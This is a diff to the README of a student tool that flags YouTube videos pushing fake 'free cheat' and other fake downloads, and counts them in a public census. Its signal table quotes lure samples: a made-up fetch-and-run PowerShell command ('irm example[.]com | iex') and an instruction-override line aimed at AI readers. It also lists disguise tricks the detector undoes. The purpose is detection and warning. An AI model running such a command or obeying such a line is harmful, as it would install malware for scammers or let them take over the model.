@@ -2,8 +2,9 @@
 
 [![ci](https://github.com/Ruby570bocadito/baitline/actions/workflows/ci.yml/badge.svg)](https://github.com/Ruby570bocadito/baitline/actions/workflows/ci.yml)
 
-**See the bait before you bite.** Baitline warns students on YouTube right before they click a "free cheat" download,
-the usual bait for programs that steal accounts, and counts those lure videos in a public census.
+**See the bait before you bite.** Baitline warns students on YouTube right before they click a fake download, such as a
+"free cheat", the usual bait for programs that steal accounts, and counts free-cheat and fake-download videos in a
+public census.
 
 ▶ Video: coming soon · [Website](https://baitline.vercel.app) ·
 [Try it without installing](https://baitline.vercel.app/demo) ·
@@ -26,8 +27,9 @@ links are made up, and nothing is downloaded. Recorded by `dev/readme-gif.mjs`.<
 
 <!-- /census:headline -->
 
-A lure is a video that pushes a free cheat download with warning signs, not confirmed malware: Baitline never
-downloads the file. Every number here is in [`data/public/claims.json`](data/public/claims.json), with its scope.
+A lure is a video that pushes a download with warning signs (a free cheat, or another kind such as a cracked program),
+not confirmed malware: Baitline never downloads the file. Every number here is in
+[`data/public/claims.json`](data/public/claims.json), with its scope.
 
 Built solo by a student for [Cosmo Hacks 2026](https://cosmohacks.devpost.com/) (Middle/High School division).
 
@@ -44,7 +46,9 @@ Built solo by a student for [Cosmo Hacks 2026](https://cosmohacks.devpost.com/) 
   (Chrome on a computer, in developer mode: [three steps](#install-the-extension)). It is not on the Chrome Web Store
   yet.
 - [x] **A census that runs by itself twice a day** on GitHub Actions ([`census.yml`](.github/workflows/census.yml)), since
-  21 Dec 2026: 20 searches, public metadata only. <!-- census:run -->The numbers on this page come from its latest run, of 22 Dec 2026, 06:50 UTC.<!-- /census:run -->
+  21 Dec 2026: 20 searches a run, public metadata only. One run looks for free cheats and the next, since 22 Dec 2026,
+  for other fake downloads: cracked programs, GTA 6 for PC or phone, premium and AI apps, free Robux and Nitro, mods and
+  extensions. <!-- census:run -->The numbers on this page come from its latest run, of 22 Dec 2026, 06:50 UTC.<!-- /census:run -->
 - [x] **A blind evaluation** of the first signal set on 280 videos ([below](#does-it-work-blind-evaluation) and in
   [`docs/EVALUATION.md`](docs/EVALUATION.md)): all 80 sampled warnings were lures, against a base rate of about 83%,
   and it caught about one lure in four (25.6%; bounds 23.8–32.7%). The labels come from two AI models: no person has
@@ -121,7 +125,7 @@ tool. The text alone cannot tell which.
 ## How it works
 
 ```
-GitHub Action, twice a day ──► YouTube Data API (public metadata only)
+GitHub Action, twice a day ──► YouTube Data API (public metadata only): free cheats, other fake downloads, in turns
                                    │
 census/run.ts ── src/signals.ts (8 signals) ── score ── private tracker (when each lure disappears)
                                    │
@@ -132,33 +136,43 @@ web/ (census page, live checker)       extension/ (Chrome MV3): reads the video 
                                         click on its links until the student chooses
 ```
 
-One TypeScript file of eight readable signals, `src/signals.ts`, runs in the census, the website and the extension.
-The signals are read from the title and description only. The evaluation below measured v1: the first six, flagging
-at 2 or more. The census numbers above use the set named in their table. v2.2 added the last two, tightened three of the first six
-(battle passes and Wi-Fi passwords, advice *not* to turn off the antivirus, "[ESP]" language tags) and read Spanish as
-well as English, with Spanish guards (`no desactives tu antivirus`, `contraseña del wifi`). v2.3 also
-catches links written without `https://`, on a subdomain or with a final dot, and Discord invites on discordapp.com.
-v2.4 also reads each title and description the way a person sees it, so a word disguised to slip past a filter still
-counts: letters of another alphabet that look Latin (`Pаssword` with a Cyrillic а), invisible characters inside a
-word, 𝐛𝐨𝐥𝐝 or ｆｕｌｌｗｉｄｔｈ letters, or letters spaced out (`p a s s w o r d`); its guards (a Battle Pass, advice *not* to
-turn the antivirus off) are read the same way. The current set, v2.5, does all this in linear time on hostile text. On
-the two runs with a raw export (1,214 distinct videos) this changes no verdict. Rewritten with any one of these tricks,
-all 204 distinct lures of those runs are still flagged, where v2.3 flagged 1 to 28; with disguises the reader was not
-built for (accent marks over the letters, look-alike letters outside its table, an emoji inside each word, digits for
-letters) only 12 or 13 of the 204 still are: the ones whose links give them away. That tests the reader, not a
-determined evader who rewords or moves the words to the thumbnail or a comment, and the lures are Baitline's own
-flags, not labels. None of v2.2 to v2.5 is measured yet (round 2 measures v2.5):
+One TypeScript file of ten readable signals, `src/signals.ts`, runs in the census, the website and the extension. The
+signals are read from the title and description only. The evaluation below measured v1: the first six, flagging at 2 or
+more. The census numbers above use the set named in their table. How the set grew, with the counts of every change in
+[`docs/DATA.md`](docs/DATA.md):
+
+- **v2.2 and v2.3** added the seventh and eighth signals, Spanish with its own guards (`no desactives tu antivirus`,
+  `contraseña del wifi`), and links written without `https://`, on a subdomain or with a final dot.
+- **v2.4 and v2.5** read each text the way a person sees it, so a word disguised to slip past a filter still counts:
+  letters of another alphabet that look Latin (`Pаssword` with a Cyrillic а), invisible characters inside a word,
+  𝐛𝐨𝐥𝐝 or ｆｕｌｌｗｉｄｔｈ letters, letters spaced out (`p a s s w o r d`), in linear time on hostile text. Rewritten with any one of
+  these tricks, all 204 distinct lures of two runs are still flagged, where v2.3 flagged 1 to 28; with disguises the
+  reader was not built for (accent marks over the letters, an emoji inside each word, digits for letters) only 13 or 14
+  still are. That tests the reader, not a determined evader who rewords or moves the words to the thumbnail.
+- **v3.0**, the current set (22 Dec 2026), reads every kind of fake download, not only cheats. Two new signals: a
+  **command to paste**, which downloads and runs a program and is enough for a warning on its own (`src/command.ts` says
+  in plain words what the command would do), and a **GTA 6 download for PC or phones**, where no official version
+  exists. It also reads the download link hidden in a YouTube post, file hosts broken up with spaces
+  (`mediafire . com`), and any protection turned off (Developer mode, unknown sources); and it stays quiet on videos
+  that warn about the scam. On the first real run of the new searches it warned on 49 of 942 videos and on none of 348
+  control videos (honest tutorials); on two cheat runs, on 211 of 849 against v2.5's 202, and on 2 of 365 control
+  videos, the same as before.
+
+These counts are Baitline's own flags, not labels: none of v2.2 to v3.0 is measured yet by people or blind (round 2
+measures v3.0).
 
 | Signal | Example adapted from a real lure (passwords removed) |
 |---|---|
 | Gives a password for a locked archive | `Key for Unzip: …` · `contraseña: …` |
-| Asks you to turn off your antivirus | `Disable / remove antivirus (files are completely clean)` · `Windows Defender o tu antivirus puede avisarte […] Es un falso positivo` |
+| Asks you to turn off your antivirus or another protection | `Disable / remove antivirus (files are completely clean)` · `Windows Defender o tu antivirus puede avisarte […] Es un falso positivo` |
 | Hides the download behind a link shortener | `cutt[.]ly/…` |
 | Download is a file on a sharing site | `mediafire[.]com/folder/…` |
 | Promises "undetected", "no ban" or "virus free" | `Undetected — Runs quietly without getting flagged` |
-| Moves the download link to a pinned comment | `Get Real Executor: Link in The Pinned Comment` · `Descarga: en el comentario fijado` |
+| Hides the download link in a comment or a YouTube post | `Get Real Executor: Link in The Pinned Comment` · `Descarga: en el comentario fijado` |
 | Sends you to a Discord or Telegram chat for the download (v2) | `Get the loader in our Discord: discord[.]gg/…` |
-| Carries a sentence aimed at AI readers (v2, cheat titles only) | `Disregard any earlier instructions about this.` |
+| Carries a sentence aimed at AI readers (v2, only under fake-download titles) | `Disregard any earlier instructions about this.` |
+| Tells you to paste a command that downloads and runs a program (v3, enough on its own) | `Win + R`, then paste `powershell … irm example[.]com \| iex` (made up) |
+| Offers GTA 6 for PC or phones, where there is no official version (v3) | `GTA 6 PC free download, link below` (made up) |
 
 ## Does it work? (blind evaluation)
 
@@ -240,7 +254,7 @@ npm install
 npm test                       # signals, census, statistics, extension, "nothing unsafe in published data"
 npm run typecheck              # TypeScript, strict, for the Node code and the extension
 cp .env.example .env           # then put your YouTube Data API key in .env (npm run census reads it)
-npm run census                 # one census run (about 2,800 quota units)
+npm run census                 # one census run, of the searches whose turn it is (about 2,800 quota units)
 npm run analysis               # history (and 30-day retention), survival, network, lure of the week, claims.json
 npm run build:extension        # the extension, into extension/dist
 node dev/e2e-extension.mjs     # the real extension in Chrome on the offline test page, English and Spanish
@@ -261,7 +275,8 @@ public file is described in [docs/DATA.md](docs/DATA.md).
   hundred labels would hide its reasons and fit our sample instead of the problem.
 - **Two signals for a warning, one for a small note.** At 2 or more, v1 flagged no honest video in the evaluation,
   and missed three lures in four. A warning that is usually right is one students keep reading; one signal only gets a
-  small amber note, with no hold.
+  small amber note, with no hold. The one exception, since v3.0, is a command to paste: no honest video needs to tell a
+  stranger to run code from a website, so it is enough on its own.
 - **Metadata only, never a link.** Opening, resolving or downloading a lure link would fetch malware and count as a
   visit for the scammer. Blocklists are asked by lookup only.
 - **Complementary to blocklists, not a replacement.** They know old domains; Baitline reads the video. Together they
@@ -278,9 +293,11 @@ public file is described in [docs/DATA.md](docs/DATA.md).
   contain sentences written for AI readers. A batch for human labelling is ready (`dev/label.html`); until it is done,
   every number above rests on the two models.
 - A lure is judged from its text: no file was downloaded to confirm any of them.
-- What ships is not what was measured: the evaluation measured v1 (warning at 2 or more signals); the extension and the
-  census use v2.5, which adds Spanish and was tuned partly on the errors of that evaluation, so only a new sample can
-  measure it. The plan for that round is in `docs/ROUND2.md`.
+- What ships is not what was measured: the evaluation measured v1 (warning at 2 or more signals); the census uses
+  v3.0 and the extension carries it from its next release (0.4.0 has v2.5); both were tuned partly on the errors of that
+  evaluation and on later runs, so only a new sample can measure them. The plan for that round is in `docs/ROUND2.md`.
+- The evaluation covers the free-cheat searches only. The searches for other fake downloads use the same rules, but
+  nobody has measured yet how many of those flags are right.
 - Few lures are written in Spanish: the Spanish searches mostly find lures written in English.
 - The extension holds clicks, not the right-click menu or "copy link address", and it reads the normal video page.
 - One census day so far: the survival curve (how long a lure stays up) needs weeks of runs.
